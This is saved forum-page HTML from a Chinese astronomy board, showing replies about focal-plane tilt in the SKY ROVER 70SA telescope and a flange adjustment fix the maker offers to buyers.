+<script type="text/javascript" reload="1">checkmgcmn('post_3592972')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_3592974" ><table id="pid3592974" class="plhin" summary="pid3592974" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3592974"   id="postnum3592974" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>8</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3592974" src="static/image/common/online_moderator.gif" />
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton3592974">发表于 2014-7-27 10:08</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–文山壮族苗族自治州 联通</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3592974">
+<div class="quote"><blockquote><font size="2"><a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=3592848&amp;ptid=296790" target="_blank"><font color="#999999">thetommy 发表于 2014-7-26 22:48</font></a></font><br />
+意思是改正后星点质量就会好了是吧？<br />
+改进后的大概什么时候会出售？</blockquote></div><br />
+正在测试焦面法兰，测试完毕之后大概下个月应该就可以量产。出厂的镜子均会配备这个。<br />
+</td></tr></table>
+
+</div>
+<div id="comment_3592974" class="cm">
+</div>
+
+<div id="post_rate_div_3592974"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition3592974"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3592974&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3592974&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3592974').innerHTML ? $('review_support_3592974').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3592974"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3592974&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3592974').innerHTML ? $('review_against_3592974').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3592974"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3592974" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3592974', 'misc.php?mod=report&rtype=post&rid=3592974&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3592974_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3592974:296790" id="a_namepost_3592974" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3592974')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_3592980" ><table id="pid3592980" class="plhin" summary="pid3592980" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3592980"   id="postnum3592980" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>9</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-125977.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=125977&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3592980" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-125977.html" target="_blank" class="xi2">crazygame12345</a>
+<em id="authorposton3592980">发表于 2014-7-27 10:18</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=125977" rel="nofollow">只看该作者</a>
+来自： 中国–辽宁–抚顺 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3592980">
+<div class="quote"><blockquote><font size="2"><a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=3592974&amp;ptid=296790" target="_blank"><font color="#999999">天虎 发表于 2014-7-27 10:08</font></a></font><br />
+正在测试焦面法兰，测试完毕之后大概下个月应该就可以量产。出厂的镜子均会配备这个。<br />
+ ...</blockquote></div><br />
+<br />
+为什么内平 场的镜子就容易对焦平面不正敏感呢？ <br />
+只是因为它做到了f5而已？<br />
+</td></tr></table>
+
+</div>
+<div id="comment_3592980" class="cm">
+<h3 class="psth xs1"><span class="icon_ring vm"></span>点评</h3>
+<div class="pstl xs1 cl">
+<div class="psta vm">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" c="1"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<a href="https://bbs.imufu.cn/space-uid-81139.html" class="xi2 xw1">天虎</a>
+</div>
+<div class="psti">
+大部分外挂的平场镜其实也有同样问题，不过可以视为以下几个原因综合：
+1、外置普通平场镜相对物镜位置是可以变化的，这个时候弥散的大小并非固定（相对纯原生系统，以及部分非原生但内置的系统，外挂的弥散斑大多数&nbsp;
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=3593006&amp;ptid=296790" class="xi2">详情</a>
+<a href="https://bbs.imufu.cn/forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3593006&amp;extra=page%3D1&amp;page=1" class="xi2" onclick="showWindow('reply', this.href)">回复</a>
+<span class="xg1">
+发表于 2014-7-27 11:24</span>
+</div>
+</div>
+</div>
+
+<div id="post_rate_div_3592980"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;">锐星CF-80II+2.5寸平场<br />
+ IEQ30，CG4PRO<br />
+QHY8L,QHY21<br />
+裕众50/210+Q5LIIM<br />
+信达小黑，QHY21<br />
+[img]http://www.7timer.com/v4/bin/astro.php?lon=104.155&amp;amp;amp;amp;amp;amp;lat=35.942&amp;amp;amp;amp;amp;amp;lang=zh-CN&amp;amp;amp;amp;amp;amp;ac=0&amp;amp;amp;amp;amp;amp;unit=metric&amp;amp;amp;amp;amp;amp;output=interna</div>
+</td>
+</tr>
+<tr id="_postposition3592980"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3592980&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3592980&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3592980').innerHTML ? $('review_support_3592980').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3592980"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3592980&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3592980').innerHTML ? $('review_against_3592980').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3592980"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3592980" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3592980', 'misc.php?mod=report&rtype=post&rid=3592980&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3592980_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3592980:296790" id="a_namepost_3592980" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3592980')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_3593006" ><table id="pid3593006" class="plhin" summary="pid3593006" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3593006"   id="postnum3593006" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>10</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=81139&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3593006" src="static/image/common/online_moderator.gif" />
+<a href="https://bbs.imufu.cn/space-uid-81139.html" target="_blank" class="xi2">天虎</a>
+<em id="authorposton3593006">发表于 2014-7-27 11:24</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=81139" rel="nofollow">只看该作者</a>
+来自： 中国–云南–文山壮族苗族自治州 联通</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3593006">
+<i class="pstatus"> 本帖最后由 天虎 于 2014-7-27 11:31 编辑 </i><br />
+<div class="quote"><blockquote><font size="2"><a href="https://bbs.imufu.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=3592980&amp;ptid=296790" target="_blank"><font color="#999999">crazygame12345 发表于 2014-7-27 10:18</font></a></font><br />
+为什么内平 场的镜子就容易对焦平面不正敏感呢？ <br />
+只是因为它做到了f5而已？<br />
+ ...</blockquote></div><br />
+大部分外挂的平场镜其实也有同样问题，不过可以视为以下几个原因综合：<br />
+1、外置普通平场镜相对物镜位置是可以变化的，这个时候弥散的大小并非固定（相对纯原生系统，以及部分非原生但内置的系统，外挂的弥散斑大多数情况下相对较大）。虽然弥散斑稍大，但大部分能量还是会相对集中，这个时间即便倾斜一点，也不会有太大问题。<br />
+2、外置的高端平场镜，一般就比较重了，设计的时候针对的物镜也可以做到极小的星点，但光轴敏感性也就出来的。重型平场镜一般都会有单独的末端法兰跟调焦座相连（物镜座不一定需要有法兰）。这个主光轴相对金工轴倾斜可能来自以下，1)物镜座跟主镜管的倾斜（小镜管容易加工并保证准度，越大越难，所以越往上走，一般会保留物镜端法兰）；2）调焦座跟镜管倾斜，这个跟第一点很类似；3）调焦管位移时候，跟调焦座并非完全轴重合（这个问题比较复杂，有可能来自调校，也有可能来自设计缺陷，还有可能来自机械加工，如公差配合情况）；4）重型负载后，调焦管跟调焦座相对运动的不重合（针对比如FTF这种级别的调焦座而言）。对极致的光学来说，任何一个倾斜角度过大，都会导致星点在一个面上失去对称型<br />
+3、平场镜本身的端面垂直度、卡口跟焦面平行度上的误差。<br />
+<br />
+其实大部分时候，在公差允许的范围内的倾斜，不会造成外挂平场有显著恶劣，但是严谨的测量的话，其实还是有变化的。<br />
+<br />
+<br />
+<br />
+下边说内置，内置跟原生的好处是星点可以做的更细，但是根据系统不同，对光轴和焦面的垂直度（三维空间），宽容量不一样。少数像类似匹滋乏结构的镜子，宽容度很小，在焦面上，那就对称且锐利，倾斜的话，星点虽然也保持一定程度锐利，但容易有尖角或者变形（这个跟画幅不支持的范围外的彗差状星点有区别）。由于70从第一版的重型（保留了很多调节螺钉），减少了近1KG以后的轻型（在原来的基础上减少了某些并非关键的螺钉，已经金工上的改良），现在的镜壁等都是非常轻的，这个就给装配带来了很多麻烦，最终出现了，为了保证光轴轴上星点质量后，导致焦面倾斜的原因。70SA不像FSQ106还有NP127这类，要么保留了物镜法兰，要么留有调焦座法兰，设计的目的是轻量化，并能使用星野赤道仪，但国内的材料以及机加水平尚不能满足在这类小型化镜管上要求的高精度配合。综合因素是多重的，我们会在下周开始陆续给早期购买的用户寄送法兰调节盘，并且不损失已有的调焦量。从第一批用户收到的情况来看，大部分镜体可以保证三个角的优良成像，少数倾斜比较厉害的个体就是两角，这些都可以通过法兰调节回来。<br />
+<br />
+<br />
+<br />
+得到了BG4AHZ授权，上周使用70SA+Q8L拍摄的NGC6960<br />
+
+<ignore_js_op>
+<style>.guestviewthumb {margin:10px auto; text-align:center;}.guestviewthumb a {font-size:12px;}.guestviewthumb_cur {cursor:url("static/image/common/scf.gif"), default; max-width:100px;}.ie6 .guestviewthumb_cur { width:100px !important;}</style>
+<div class="guestviewthumb">
+<div style="margin: 0 auto;">
+<img id="aimg_681224" class="guestviewthumb_cur" aid="681224" src="static/image/common/none.gif" onclick="showWindow('login', 'member.php?mod=logging&action=login'+'&referer='+encodeURIComponent(location))" onerror="javascript:if(this.getAttribute('makefile')){this.src=this.getAttribute('makefile'); this.removeAttribute('makefile');}" file="https://bbs.imufu.cn/data/attachment/image/000/68/12/24_100_100.jpg" makefile="forum.php?mod=image&aid=681224&size=100x100&key=a2854af8b4ad868e&type=1" inpost="1" alt="NGC6960.jpg" title="NGC6960.jpg"/>
+<br>
+<a href="member.php?mod=logging&amp;action=login" onclick="showWindow('login', this.href+'&referer='+encodeURIComponent(location));">登录/注册后可看大图</a>
+</div>
+</div>
+
+<div class="tip tip_4 aimg_tip" id="aimg_681224_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>NGC6960.jpg</strong> <em class="xg1">(1.4 MB, 下载次数: 0)</em></p>
+<p>
+<a href="https://bbs.imufu.cn/forum.php?mod=attachment&amp;aid=NjgxMjI0fGUyNzA1MWNkfDE3OTcwODg5NDZ8MHwyOTY3OTA%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+&nbsp;<a href="javascript:;" onclick="showWindow(this.id, this.getAttribute('url'), 'get', 0);" id="savephoto_681224" url="home.php?mod=spacecp&amp;ac=album&amp;op=saveforumphoto&amp;aid=681224&amp;handlekey=savephoto_681224">保存到相册</a>
+
+</p>
+
+<p class="xg1 y">2014-7-27 11:31 上传</p>
+
+</div>
+</div>
+
+</ignore_js_op>
+<br />
+<br />
+<br />
+</td></tr></table>
+
+</div>
+<div id="comment_3593006" class="cm">
+</div>
+
+<div id="post_rate_div_3593006"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><a href="http://www.sky-rover.cn" target="_blank">SKY ROVER精品望远镜系列</a><br />
+公司地址：云南省昆明市高新区科华路21号左岸公寓B栋3单元403室<br />
+联系电话：0871-64605908&nbsp; &nbsp;&nbsp; &nbsp; 联系人：黄先生（QQ:1617209768）<br />
+淘宝店铺专卖：<a href="https://shop588996410.taobao.com/" target="_blank">https://shop588996410.taobao.com/</a><br />
+网址：<a href="http://www.sky-rover.com" target="_blank">www.sky-rover.com</a></div>
+</td>
+</tr>
+<tr id="_postposition3593006"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3593006&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3593006&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3593006').innerHTML ? $('review_support_3593006').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3593006"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3593006&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3593006').innerHTML ? $('review_against_3593006').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3593006"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3593006" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3593006', 'misc.php?mod=report&rtype=post&rid=3593006&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3593006_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3593006:296790" id="a_namepost_3593006" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3593006')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+<script type="text/javascript" reload="1">
+aimgcount[3593006] = ['681224'];
+attachimggroup(3593006);
+var aimgfid = 0;
+</script>
+</div><div id="post_3593036" ><table id="pid3593036" class="plhin" summary="pid3593036" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3593036"   id="postnum3593036" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>11</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-187268.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=187268&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3593036" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-187268.html" target="_blank" class="xi2">xunmei</a>
+<em id="authorposton3593036">发表于 2014-7-27 12:05</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=187268" rel="nofollow">只看该作者</a>
+来自： 中国–四川–乐山 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3593036">
+看到上面的回复，感觉自己购买裕众的产品是对了。第一次小型匹兹阀产品出来能及时认真对待客户，这才是民族企业崛起的态度。</td></tr></table>
+
+</div>
+<div id="comment_3593036" class="cm">
+</div>
+
+<div id="post_rate_div_3593036"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block; text-align:center;"
+     data-ad-layout="in-article"
+     data-ad-format="fluid"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="9431240026"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></div>
+</td>
+</tr>
+<tr id="_postposition3593036"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3593036&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3593036&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3593036').innerHTML ? $('review_support_3593036').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3593036"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3593036&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3593036').innerHTML ? $('review_against_3593036').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3593036"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3593036" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3593036', 'misc.php?mod=report&rtype=post&rid=3593036&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3593036_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3593036:296790" id="a_namepost_3593036" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3593036')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_3593414" ><table id="pid3593414" class="plhin" summary="pid3593414" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3593414"   id="postnum3593414" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>12</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-190389.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=190389&size=small" class="user_avatar"></a>
+<em class="authicn fico-person fic4 fnmr vm" id="authicon3593414" title="楼主"></em>
+&nbsp;楼主<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/space-uid-190389.html" target="_blank" class="xi2">thetommy</a>
+<em id="authorposton3593414">发表于 2014-7-27 23:14</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=190389" rel="nofollow">只看该作者</a>
+来自： 中国–广东–深圳 电信</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3593414">
+能够直面产品的缺陷，并及时跟进解决，这是符合互联网时代做产品的思路的，入一个！</td></tr></table>
+
+</div>
+<div id="comment_3593414" class="cm">
+</div>
+
+<div id="post_rate_div_3593414"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign"><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-0430746722172698"
+     crossorigin="anonymous"></script>
+<ins class="adsbygoogle"
+     style="display:block; text-align:center;"
+     data-ad-layout="in-article"
+     data-ad-format="fluid"
+     data-ad-client="ca-pub-0430746722172698"
+     data-ad-slot="9431240026"></ins>
+<script>
+     (adsbygoogle = window.adsbygoogle || []).push({});
+</script></div>
+</td>
+</tr>
+<tr id="_postposition3593414"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3593414&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3593414&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3593414').innerHTML ? $('review_support_3593414').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3593414"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3593414&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3593414').innerHTML ? $('review_against_3593414').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3593414"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3593414" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3593414', 'misc.php?mod=report&rtype=post&rid=3593414&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3593414_menu" class="p_pop mgcmn" style="display: none;">
+<li><a href="https://bbs.imufu.cn/home.php?mod=magic&amp;mid=namepost&amp;idtype=pid&amp;id=3593414:296790" id="a_namepost_3593414" onclick="showWindow(this.id, this.href)"><img src="static/image/magic/namepost.small.gif" />显身卡</a><li>
+</ul>
+<script type="text/javascript" reload="1">checkmgcmn('post_3593414')</script>
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+</tr>
+</table>
+</div><div id="post_3595207" ><table id="pid3595207" class="plhin" summary="pid3595207" cellspacing="0" cellpadding="0">
+<tr>
+ <a name="lastpost"></a><td class="plc" style="width:100%">
+<div class="pi" style="height:48px">
+<strong>
+<a href="https://bbs.imufu.cn/forum.php?mod=redirect&goto=findpost&ptid=296790&pid=3595207"   id="postnum3595207" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>13</em>楼</a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<a href="https://bbs.imufu.cn/space-uid-181496.html" target="_blank" class="xi2 z avt" style="padding-right:10px;"><img src="https://bbs.imufu.cn/uc_server/avatar.php?uid=181496&size=small" class="user_avatar"></a>
+<img class="authicn vm" id="authicon3595207" src="static/image/common/online_member.gif" />
+<a href="https://bbs.imufu.cn/space-uid-181496.html" target="_blank" class="xi2">ecloud</a>
+<em id="authorposton3595207">发表于 2014-7-30 17:11</em>
+<span class="pipe">|</span>
+<a href="https://bbs.imufu.cn/forum.php?mod=viewthread&amp;tid=296790&amp;page=1&amp;authorid=181496" rel="nofollow">只看该作者</a>
+来自： 美国 花旗集团</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz"><table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_3595207">
+这个所谓的星点不好，是边缘跟自己的中心比的<br />
+如果跟那些中低端外置平场镜比起来的话，还是好一些的</td></tr></table>
+
+</div>
+<div id="comment_3595207" class="cm">
+</div>
+
+<div id="post_rate_div_3595207"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:100px;"><strong><font color="Red">人类的灵魂还是没有从重力的束缚中解脱出来</font></strong></div>
+</td>
+</tr>
+<tr id="_postposition3595207"></tr>
+<tr>
+<td class="plc" style="overflow:visible; width:100%">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="fastre" href="forum.php?mod=post&amp;action=reply&amp;fid=27&amp;tid=296790&amp;repquote=3595207&amp;extra=page%3D1&amp;page=1" onclick="showWindow('reply', this.href)">回复</a>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=296790&amp;pid=3595207&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_support_3595207').innerHTML ? $('review_support_3595207').innerHTML : 0) + ' 人顶~'">顶~ <span id="review_support_3595207"></span></a>
+<a class="replysubtract" href="forum.php?mod=misc&amp;action=postreview&amp;do=against&amp;tid=296790&amp;pid=3595207&amp;hash=79883941"  onclick="showWindow('login', this.href)" onmouseover="this.title = ($('review_against_3595207').innerHTML ? $('review_against_3595207').innerHTML : 0) + ' 人砸~'">砸~ <span id="review_against_3595207"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" id="mgc_post_3595207" onmouseover="showMenu(this.id)" class="showmenu">使用道具</a>
+<a href="javascript:;" onclick="showWindow('miscreport3595207', 'misc.php?mod=report&rtype=post&rid=3595207&tid=296790&fid=27', 'get', -1);return false;">举报</a>
+</p>
+
+<ul id="mgc_post_3595207_menu" class="p_pop mgcmn" style="display: none;">
